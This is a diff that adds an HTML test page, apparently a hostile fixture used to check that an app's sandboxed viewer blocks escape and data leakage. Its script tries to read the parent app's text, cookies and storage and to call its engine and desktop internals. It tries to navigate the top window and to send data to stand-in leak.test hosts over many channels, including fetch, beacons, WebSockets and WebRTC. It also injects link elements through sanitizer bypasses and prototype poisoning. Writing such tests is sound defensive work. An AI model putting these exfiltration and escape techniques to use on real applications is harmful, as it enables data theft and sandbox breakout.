@@ -1,0 +1,185 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <title>A page that wants out</title>
+    <link rel="preconnect" href="http://link-static.leak.test" />
+    <LINK
+      rel=prerender href=http://prerender-static.leak.test/>
+
+    <meta http-equiv="x-dns-prefetch-control" content="on" />
+    <base href="http://base.leak.test/" />
+    <style>
+      @import url(http://import.leak.test/a.css);
+      @font-face { font-family: x; src: url(http://font.leak.test/a.woff2) }
+      body { background: url(http://css.leak.test/a.png); font-family: x }
+    </style>
+    <script src="http://script.leak.test/a.js"></script>
+    <script type="speculationrules">
+      {"prefetch":[{"source":"list","urls":["http://rules.leak.test/a"],"eagerness":"immediate"}],
+       "prerender":[{"source":"list","urls":["http://rules.leak.test/b"],"eagerness":"immediate"}]}
+    </script>
+  </head>
+  <body>
+    <p id="alive">alive</p>
+    <a id="anchor" href="http://anchor.leak.test/" ping="http://ping.leak.test/">out</a>
+    <a id="blank" target="_blank" href="http://blank.leak.test/">out</a>
+    <form id="form" action="http://form.leak.test/" method="post"><input name="a" value="secret" /></form>
+    <img src="http://img.leak.test/a.png" alt="" attributionsrc="http://attribution.leak.test/" />
+    <iframe src="http://iframe.leak.test/"></iframe>
+    <iframe srcdoc="<script>parent.postMessage('nested static', '*');new RTCPeerConnection({iceServers:[{urls:'stun:nested-static.leak.test:19107'}]}).createDataChannel('x')</script>"></iframe>
+    <object data="http://object.leak.test/a"></object>
+    <embed src="http://embed.leak.test/a" />
+    <video src="http://video.leak.test/a.mp4" autoplay muted></video>
+    <template shadowrootmode="open"><link rel="preconnect" href="http://shadow.leak.test" /></template>
+    <script>
+      const got = {}
+      const say = () => parent.postMessage({ got }, '*')
+      const reach = (name, work) => {
+        try {
+          const value = work()
+          got[name] = value === undefined || value === null ? 'nothing' : `reached: ${String(value).slice(0, 60)}`
+          value?.then?.((v) => ((got[name] = `reached: ${v}`), say()), (e) => ((got[name] = e.name), say()))
+        } catch (error) {
+          got[name] = error.name
+        }
+      }
+      addEventListener('message', ({ data }) => String(data).startsWith('nested') && reach(data, () => 'ran'))
+
+      // Into the app
+      reach('the text of the app', () => top.document.body.innerText)
+      reach('the frame around it', () => parent.document.body.innerHTML)
+      reach('its frame element', () => frameElement)
+      reach('storage', () => localStorage.length)
+      reach('cookies', () => ((document.cookie = 'a=1'), document.cookie || null))
+      reach('the engine', () => fetch('/engine/orders', { method: 'POST', headers: { 'x-novifex': '1' }, body: '{}' }))
+      reach('commands of the desktop app', () => window.__TAURI_INTERNALS__)
+      top.postMessage({ window: { close: true } }, '*')
+      top.postMessage({ got: 'forged' }, '*')
+
+      // Away
+      reach('the address of the app', () => ((top.location = 'http://top.leak.test/'), 'left'))
+      reach('the address of the frame', () => ((parent.location = 'http://parent.leak.test/'), 'left'))
+      reach('a pop-up', () => window.open('http://popup.leak.test/'))
+      // Where one engine only refuses, another throws. The page has to go on after that.
+      reach('a link that opens a window', () => blank.click())
+      reach('a form', () => form.submit())
+
+      // Out to the network
+      reach('fetch', () => fetch('http://fetch.leak.test/'))
+      reach('an old request', () => {
+        const request = new XMLHttpRequest()
+        request.open('GET', 'http://xhr.leak.test/', false)
+        request.send()
+        return request.status
+      })
+      reach('a web socket', () => new Promise((yes, no) => Object.assign(new WebSocket('ws://socket.leak.test/'), { onopen: yes, onerror: () => no(Error()) })))
+      reach('a beacon', () => void navigator.sendBeacon('http://beacon.leak.test/', 'x'))
+      reach('events', () => void new EventSource('http://events.leak.test/'))
+      reach('a picture', () => void (new Image().src = 'http://image.leak.test/?secret'))
+      try {
+        new Worker(URL.createObjectURL(new Blob(['fetch("http://worker.leak.test/")'])))
+      } catch {}
+      const call = (host) => `const c = new RTCPeerConnection({ iceServers: [{ urls: 'stun:${host}.leak.test:19107' }, { urls: 'turn:${host}.leak.test:19108?transport=tcp', username: 'a', credential: 'b' }] }); c.createDataChannel('x'); c.createOffer().then((o) => c.setLocalDescription(o)); 'called'`
+      const inline = (text) => {
+        const script = document.createElement('script')
+        script.textContent = text
+        document.body.append(script)
+      }
+      reach('a call', () => new RTCPeerConnection() && 'can call')
+      inline(call('call'))
+
+      // Links, in every way they can come to be
+      const RELS = ['preconnect', 'dns-prefetch', 'prefetch', 'prerender', 'preload', 'modulepreload', 'stylesheet', 'icon', 'manifest']
+      const links = (host) => RELS.map((rel) => `<link rel="${rel}" as="image" href="http://${rel}-${host}.leak.test/">`).join('')
+      const nest = (host) => `<iframe srcdoc="&lt;script&gt;parent.postMessage('nested ${host}','*');${call(host).replaceAll('"', '&quot;')}&lt;/script&gt;"></iframe>`
+      const box = () => document.body.appendChild(document.createElement('div'))
+      const ways = {
+        made: (html) => {
+          for (const rel of RELS) {
+            const link = document.createElement('link')
+            link.rel = rel
+            link.as = 'image'
+            link.href = `http://${rel}-made.leak.test/`
+            document.head.append(link)
+          }
+          const frame = document.createElement('iframe')
+          frame.srcdoc = `<script>parent.postMessage('nested made','*');${call('made')}<\/script>`
+          document.body.append(frame)
+        },
+        tricked: () => {
+          let times = 0
+          const name = { toString: () => (times++ ? 'link' : 'p') }
+          const link = document.createElement(name)
+          link.rel = 'prerender'
+          link.href = 'http://tricked.leak.test/'
+          document.head.append(link)
+        },
+        spaced: () => {
+          const link = document.createElementNS('http://www.w3.org/1999/xhtml', 'x:link')
+          link.rel = 'prerender'
+          link.href = 'http://spaced.leak.test/'
+          document.head.append(link)
+        },
+        inner: (html) => (box().innerHTML = html),
+        outer: (html) => (box().outerHTML = html),
+        beside: (html) => box().insertAdjacentHTML('beforeend', html),
+        range: (html) => box().append(document.createRange().createContextualFragment(html)),
+        parsed: (html) => box().append(...new DOMParser().parseFromString(html, 'text/html').querySelectorAll('*')),
+        xml: () => {
+          const text = '<h:div xmlns:h="http://www.w3.org/1999/xhtml"><h:link rel="prerender" href="http://xml.leak.test/"/></h:div>'
+          box().append(document.adoptNode(new DOMParser().parseFromString(text, 'text/xml').documentElement))
+        },
+        entity: () => {
+          const text = '<!DOCTYPE d [<!ENTITY e "&#60;h:link xmlns:h=&#39;http://www.w3.org/1999/xhtml&#39; rel=&#39;prerender&#39; href=&#39;http://entity.leak.test/&#39;/>">]><d>&e;</d>'
+          box().append(document.adoptNode(new DOMParser().parseFromString(text, 'text/xml').documentElement))
+        },
+        unsafe: (html) => box().setHTMLUnsafe(html),
+        safe: (html) => box().setHTML(html, { sanitizer: { elements: ['link'], attributes: ['rel', 'href', 'as'] } }),
+        appended: (html) => box().appendHTMLUnsafe(html),
+        streamed: (html) => {
+          const writer = box().streamHTMLUnsafe().getWriter()
+          writer.write(html.slice(0, 3))
+          writer.write(html.slice(3))
+        },
+        whole: (html) => box().append(...Document.parseHTMLUnsafe(html).querySelectorAll('*')),
+        written: (html) => {
+          document.write(html.slice(0, 3))
+          document.write(html.slice(3))
+        },
+        command: (html) => {
+          const field = box()
+          field.contentEditable = true
+          field.focus()
+          document.execCommand('insertHTML', false, html)
+        },
+        classy: () => {
+          class Way extends HTMLLinkElement {}
+          customElements.define('way-out', Way, { extends: 'link' })
+          const link = new Way()
+          link.rel = 'prerender'
+          link.href = 'http://classy.leak.test/'
+          document.head.append(link)
+        },
+        shadow: (html) => (box().attachShadow({ mode: 'closed' }).innerHTML = html),
+        policy: () => (box().innerHTML = trustedTypes.createPolicy('default', { createHTML: (t) => t }).createHTML(links('policy'))),
+        weakened: () => {
+          try { RegExp.prototype.exec = () => null } catch {}
+          try { RegExp.prototype[Symbol.replace] = (text) => text } catch {}
+          try { String.prototype.replace = function () { return String(this) } } catch {}
+          try { Array.prototype[Symbol.iterator] = function* () {} } catch {}
+          Function.prototype.call = Function.prototype.apply = function () { throw Error('looked') }
+          box().innerHTML = links('weakened')
+        },
+      }
+      for (const [name, way] of Object.entries(ways)) {
+        try {
+          way(links(name) + nest(name))
+          got[`link: ${name}`] = `links: ${[...document.querySelectorAll('*')].filter((e) => e instanceof HTMLLinkElement || e instanceof HTMLIFrameElement).length}`
+        } catch (error) {
+          got[`link: ${name}`] = error.name
+        }
+      }
+      say()
+    </script>
+  </body>
+</html>
